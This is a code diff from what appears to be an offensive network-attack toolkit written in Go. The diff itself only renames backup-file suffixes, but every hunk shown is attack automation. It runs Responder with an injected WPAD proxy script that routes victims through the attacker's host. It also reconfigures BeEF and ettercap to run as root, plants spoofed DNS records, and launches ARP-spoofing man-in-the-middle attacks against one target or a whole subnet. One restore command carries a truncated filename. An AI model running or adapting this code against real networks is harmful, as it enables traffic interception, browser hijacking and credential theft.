@@ -607,9 +607,9 @@ func PacketSniffer(NeMode, RHost string) {
 }
 
 func KillerResponder(IFace, LHost string) {
-    filePath :=  filepath.Join(utils.NetworkTools, "/responder/Responder.conf.bak_africana")
+    filePath :=  filepath.Join(utils.NetworkTools, "/responder/Responder.conf.bak_afr")
     if _, err := os.Stat(filePath); os.IsNotExist(err) {
-        subprocess.Run("cp %s/responder/Responder.conf %s/responder/Responder.conf.bak_africana", utils.NetworkTools, utils.NetworkTools)
+        subprocess.Run("cp %s/responder/Responder.conf %s/responder/Responder.conf.bak_afr", utils.NetworkTools, utils.NetworkTools)
         newString  := fmt.Sprintf(`WPADScript = function FindProxyForURL(url, host)[if ((host == "localhost") || shExpMatch(host, "localhost.*") ||(host == "127.0.0.1") || isPlainHostName(host)) return "DIRECT"; if (dnsDomainIs(host, "ProxySrv")||shExpMatch(host, "(*.ProxySrv|ProxySrv)")) return "DIRECT"; return 'PROXY %s:3128; PROXY %s:3141; DIRECT';]'`, utils.LHost, utils.LHost)
 
         filesToReplacements := map[string]map[string]string{
@@ -621,12 +621,12 @@ func KillerResponder(IFace, LHost string) {
         utils.Editors(filesToReplacements)
 
         subprocess.Run(`cd %s/responder/; %s Responder.py -I %s -Pdv`, utils.NetworkTools, utils.VenvPython, utils.IFace)
-        subprocess.Run(`rm -rf %s/responder/Responder.conf; mv %s/responder/Responder.conf.bak_africana %s/responder/Responder.conf`, utils.NetworkTools, utils.NetworkTools, utils.NetworkTools)
+        subprocess.Run(`rm -rf %s/responder/Responder.conf; mv %s/responder/Responder.conf.bak_afr %s/responder/Responder.conf`, utils.NetworkTools, utils.NetworkTools, utils.NetworkTools)
         return
 
     } else {
         subprocess.Run("cd %s/responder/; %s Responder.py -I %s -Pdv", utils.NetworkTools, utils.VenvPython, utils.IFace)
-        subprocess.Run("rm -rf %s/responder/Responder.conf; mv %s/responder/Responder.conf.bak_africana %s/responder/Responder.conf", utils.NetworkTools, utils.NetworkTools, utils.NetworkTools)
+        subprocess.Run("rm -rf %s/responder/Responder.conf; mv %s/responder/Responder.conf.bak_afr %s/responder/Responder.conf", utils.NetworkTools, utils.NetworkTools, utils.NetworkTools)
         return
     }
 }
@@ -637,9 +637,9 @@ func BeefEttercap(NeMode, LHost, RHost, IFace, BeefPasswd, FakeDns, GateWay stri
     }
     switch strings.ToLower(utils.NeMode) {
     case "one":
-        filePath := "/etc/beef-xss/config.yaml.bak_africana"
+        filePath := "/etc/beef-xss/config.yaml.bak_afr"
         if _, err := os.Stat(filePath); os.IsNotExist(err) {
-            subprocess.Run(`cp -rf /etc/beef-xss/config.yaml /etc/beef-xss/config.yaml.bak_africana`)
+            subprocess.Run(`cp -rf /etc/beef-xss/config.yaml /etc/beef-xss/config.yaml.bak_afr`)
 
             newString := fmt.Sprintf(`passwd: "%s"`,utils.BeefPass)
             filesToReplacements := map[string]map[string]string{
@@ -650,9 +650,9 @@ func BeefEttercap(NeMode, LHost, RHost, IFace, BeefPasswd, FakeDns, GateWay stri
             utils.Editors(filesToReplacements)
             subprocess.Run(`chown -R beef-xss:beef-xss /usr/share/beef-xss/./config.yaml`)
 
-            filePath := "/usr/lib/systemd/system/beef-xss.service.bak_africana"
+            filePath := "/usr/lib/systemd/system/beef-xss.service.bak_afr"
             if _, err := os.Stat(filePath); os.IsNotExist(err) {
-                subprocess.Run(`cp -rf /usr/lib/systemd/system/beef-xss.service /usr/lib/systemd/system/beef-xss.service.bak_africana`)
+                subprocess.Run(`cp -rf /usr/lib/systemd/system/beef-xss.service /usr/lib/systemd/system/beef-xss.service.bak_afr`)
                 filesToReplacements := map[string]map[string]string{
                     "/usr/lib/systemd/system/beef-xss.service": {
                         `=beef-xss`: `=root`,
@@ -664,9 +664,9 @@ func BeefEttercap(NeMode, LHost, RHost, IFace, BeefPasswd, FakeDns, GateWay stri
             subprocess.Run(`systemctl daemon-reload`)
             }
 
-            filePathO := "/etc/ettercap/etter.conf.bak_africana"
+            filePathO := "/etc/ettercap/etter.conf.bak_afr"
             if _, err := os.Stat(filePathO); os.IsNotExist(err) {
-                subprocess.Run(`cp -rf /etc/ettercap/etter.conf /etc/ettercap/etter.conf.bak_africana`)
+                subprocess.Run(`cp -rf /etc/ettercap/etter.conf /etc/ettercap/etter.conf.bak_afr`)
                 filesToReplacements := map[string]map[string]string{
                     "/etc/ettercap/etter.conf": {
                         `ec_uid = 65534`: `ec_uid = 0`,
@@ -680,9 +680,9 @@ func BeefEttercap(NeMode, LHost, RHost, IFace, BeefPasswd, FakeDns, GateWay stri
             utils.Editors(filesToReplacements)
             }
 
-            filePathT := "/etc/ettercap/etter.dns.bak_africana"
+            filePathT := "/etc/ettercap/etter.dns.bak_afr"
             if _, err := os.Stat(filePathT); os.IsNotExist(err) {
-                subprocess.Run(`cp -rf /etc/ettercap/etter.dns /etc/ettercap/etter.dns.bak_africana`)
+                subprocess.Run(`cp -rf /etc/ettercap/etter.dns /etc/ettercap/etter.dns.bak_afr`)
                 newString  := fmt.Sprintf("# vim:ts=8:noexpandtab\n%s%s%s", utils.FakeDns, " A ", utils.LHost)
                 filesToReplacements := map[string]map[string]string{
                     "/etc/ettercap/etter.dns": {
@@ -713,14 +713,14 @@ func BeefEttercap(NeMode, LHost, RHost, IFace, BeefPasswd, FakeDns, GateWay stri
             subprocess.Run(`xdg-open "http://%s:3000/ui/panel" 2>/dev/null`, utils.LHost)
             subprocess.Run(`ettercap -TQi %s -M arp:remote -P dns_spoof  /%s// /%s//`, utils.IFace, utils.RHost, utils.GateWay)
             subprocess.Run(`systemctl stop apache2.service beef-xss.service`)
-            subprocess.Run(`rm -rf /var/www/html/index.html; rm -rf /var/www/html/index_files; mv /var/www/html/.Files/* /var/www/html/; rm -rf /var/www/html/.Files/; rm -rf /etc/ettercap/etter.conf; rm -rf /etc/ettercap/etter.dns; mv /etc/ettercap/etter.conf.bak_africana /etc/ettercap/etter.conf; mv /etc/ettercap/etter.dns.bak_africana /etc/ettercap/etter.dn`)
+            subprocess.Run(`rm -rf /var/www/html/index.html; rm -rf /var/www/html/index_files; mv /var/www/html/.Files/* /var/www/html/; rm -rf /var/www/html/.Files/; rm -rf /etc/ettercap/etter.conf; rm -rf /etc/ettercap/etter.dns; mv /etc/ettercap/etter.conf.bak_afr /etc/ettercap/etter.conf; mv /etc/ettercap/etter.dns.bak_afr /etc/ettercap/etter.dn`)
             subprocess.Run(`systemctl -l --no-pager status apache2.service beef-xss.service`)
             return
 
     case "all":
-        filePath := "/etc/beef-xss/config.yaml.bak_africana"
+        filePath := "/etc/beef-xss/config.yaml.bak_afr"
         if _, err := os.Stat(filePath); os.IsNotExist(err) {
-            subprocess.Run(`cp -rf /etc/beef-xss/config.yaml /etc/beef-xss/config.yaml.bak_africana`)
+            subprocess.Run(`cp -rf /etc/beef-xss/config.yaml /etc/beef-xss/config.yaml.bak_afr`)
 
             newString := fmt.Sprintf(`passwd: "%s"`,utils.BeefPass)
             filesToReplacements := map[string]map[string]string{
@@ -731,9 +731,9 @@ func BeefEttercap(NeMode, LHost, RHost, IFace, BeefPasswd, FakeDns, GateWay stri
             utils.Editors(filesToReplacements)
             subprocess.Run(`chown -R beef-xss:beef-xss /usr/share/beef-xss/./config.yaml`)
 
-            filePath := "/usr/lib/systemd/system/beef-xss.service.bak_africana"
+            filePath := "/usr/lib/systemd/system/beef-xss.service.bak_afr"
             if _, err := os.Stat(filePath); os.IsNotExist(err) {
-                subprocess.Run(`cp -rf /usr/lib/systemd/system/beef-xss.service /usr/lib/systemd/system/beef-xss.service.bak_africana`)
+                subprocess.Run(`cp -rf /usr/lib/systemd/system/beef-xss.service /usr/lib/systemd/system/beef-xss.service.bak_afr`)
                 filesToReplacements := map[string]map[string]string{
                     "/usr/lib/systemd/system/beef-xss.service": {
                         `=beef-xss`: `=root`,
@@ -745,9 +745,9 @@ func BeefEttercap(NeMode, LHost, RHost, IFace, BeefPasswd, FakeDns, GateWay stri
             subprocess.Run(`systemctl daemon-reload`)
             }
 
-            filePathO := "/etc/ettercap/etter.conf.bak_africana"
+            filePathO := "/etc/ettercap/etter.conf.bak_afr"
             if _, err := os.Stat(filePathO); os.IsNotExist(err) {
-                subprocess.Run(`cp -rf /etc/ettercap/etter.conf /etc/ettercap/etter.conf.bak_africana`)
+                subprocess.Run(`cp -rf /etc/ettercap/etter.conf /etc/ettercap/etter.conf.bak_afr`)
                 filesToReplacements := map[string]map[string]string{
                     "/etc/ettercap/etter.conf": {
                         `ec_uid = 65534`: `ec_uid = 0`,
@@ -761,9 +761,9 @@ func BeefEttercap(NeMode, LHost, RHost, IFace, BeefPasswd, FakeDns, GateWay stri
             utils.Editors(filesToReplacements)
             }
 
-            filePathT := "/etc/ettercap/etter.dns.bak_africana"
+            filePathT := "/etc/ettercap/etter.dns.bak_afr"
             if _, err := os.Stat(filePathT); os.IsNotExist(err) {
-                subprocess.Run(`cp -rf /etc/ettercap/etter.dns /etc/ettercap/etter.dns.bak_africana`)
+                subprocess.Run(`cp -rf /etc/ettercap/etter.dns /etc/ettercap/etter.dns.bak_afr`)
                 newString  := fmt.Sprintf("# vim:ts=8:noexpandtab\n%s%s%s", utils.FakeDns, " A ", utils.LHost)
                 filesToReplacements := map[string]map[string]string{
                     "/etc/ettercap/etter.dns": {
@@ -793,7 +793,7 @@ func BeefEttercap(NeMode, LHost, RHost, IFace, BeefPasswd, FakeDns, GateWay stri
             subprocess.Run(`xdg-open "http://%s:3000/ui/panel" 2>/dev/null`, utils.LHost)
             subprocess.Run(`ettercap -TQi %s -M arp:remote -P dns_spoof ///`, utils.IFace)
             subprocess.Run(`systemctl stop apache2.service beef-xss.service`)
-            subprocess.Run(`rm -rf /var/www/html/index.html; rm -rf /var/www/html/index_files; mv /var/www/html/.Files/* /var/www/html/; rm -rf /var/www/html/.Files/; rm -rf /etc/ettercap/etter.conf; rm -rf /etc/ettercap/etter.dns; mv /etc/ettercap/etter.conf.bak_africana /etc/ettercap/etter.conf; mv /etc/ettercap/etter.dns.bak_africana /etc/ettercap/etter.dns`)
+            subprocess.Run(`rm -rf /var/www/html/index.html; rm -rf /var/www/html/index_files; mv /var/www/html/.Files/* /var/www/html/; rm -rf /var/www/html/.Files/; rm -rf /etc/ettercap/etter.conf; rm -rf /etc/ettercap/etter.dns; mv /etc/ettercap/etter.conf.bak_afr /etc/ettercap/etter.conf; mv /etc/ettercap/etter.dns.bak_afr /etc/ettercap/etter.dns`)
             subprocess.Run(`systemctl -l --no-pager status apache2.service beef-xss.service`)
             return
     default:
@@ -808,9 +808,9 @@ func BeefBettercap(NeMode, LHost, RHost, IFace, BeefPasswd, FakeDns, GateWay str
     }
     switch strings.ToLower(utils.NeMode) {
     case "one":
-        filePath := "/etc/beef-xss/config.yaml.bak_africana"
+        filePath := "/etc/beef-xss/config.yaml.bak_afr"
         if _, err := os.Stat(filePath); os.IsNotExist(err) {
-            subprocess.Run(`cp -rf /etc/beef-xss/config.yaml /etc/beef-xss/config.yaml.bak_africana`)
+            subprocess.Run(`cp -rf /etc/beef-xss/config.yaml /etc/beef-xss/config.yaml.bak_afr`)
             newString := fmt.Sprintf(`passwd: "%s"`,utils.BeefPass)
             filesToReplacements := map[string]map[string]string{
                 "/etc/beef-xss/config.yaml": {
@@ -820,9 +820,9 @@ func BeefBettercap(NeMode, LHost, RHost, IFace, BeefPasswd, FakeDns, GateWay str
             utils.Editors(filesToReplacements)
             subprocess.Run(`chown -R beef-xss:beef-xss /usr/share/beef-xss/./config.yaml`)
 
-            filePath := "/usr/lib/systemd/system/beef-xss.service.bak_africana"
+            filePath := "/usr/lib/systemd/system/beef-xss.service.bak_afr"
             if _, err := os.Stat(filePath); os.IsNotExist(err) {
-                subprocess.Run(`cp -rf /usr/lib/systemd/system/beef-xss.service /usr/lib/systemd/system/beef-xss.service.bak_africana`)
+                subprocess.Run(`cp -rf /usr/lib/systemd/system/beef-xss.service /usr/lib/systemd/system/beef-xss.service.bak_afr`)
                 filesToReplacements := map[string]map[string]string{
                     "/usr/lib/systemd/system/beef-xss.service": {
                         `=beef-xss`: `=root`,
@@ -858,9 +858,9 @@ func BeefBettercap(NeMode, LHost, RHost, IFace, BeefPasswd, FakeDns, GateWay str
             return
 
     case "all":
-        filePath := "/etc/beef-xss/config.yaml.bak_africana"
+        filePath := "/etc/beef-xss/config.yaml.bak_afr"
         if _, err := os.Stat(filePath); os.IsNotExist(err) {
-            subprocess.Run(`cp -rf /etc/beef-xss/config.yaml /etc/beef-xss/config.yaml.bak_africana`)
+            subprocess.Run(`cp -rf /etc/beef-xss/config.yaml /etc/beef-xss/config.yaml.bak_afr`)
 
             newString := fmt.Sprintf(`passwd: "%s"`,utils.BeefPass)
             filesToReplacements := map[string]map[string]string{
@@ -871,9 +871,9 @@ func BeefBettercap(NeMode, LHost, RHost, IFace, BeefPasswd, FakeDns, GateWay str
             utils.Editors(filesToReplacements)
             subprocess.Run(`chown -R beef-xss:beef-xss /usr/share/beef-xss/./config.yaml`)
 
-            filePath := "/usr/lib/systemd/system/beef-xss.service.bak_africana"
+            filePath := "/usr/lib/systemd/system/beef-xss.service.bak_afr"
             if _, err := os.Stat(filePath); os.IsNotExist(err) {
-                subprocess.Run(`cp -rf /usr/lib/systemd/system/beef-xss.service /usr/lib/systemd/system/beef-xss.service.bak_africana`)
+                subprocess.Run(`cp -rf /usr/lib/systemd/system/beef-xss.service /usr/lib/systemd/system/beef-xss.service.bak_afr`)
                 filesToReplacements := map[string]map[string]string{
                     "/usr/lib/systemd/system/beef-xss.service": {
                         `=beef-xss`: `=root`,
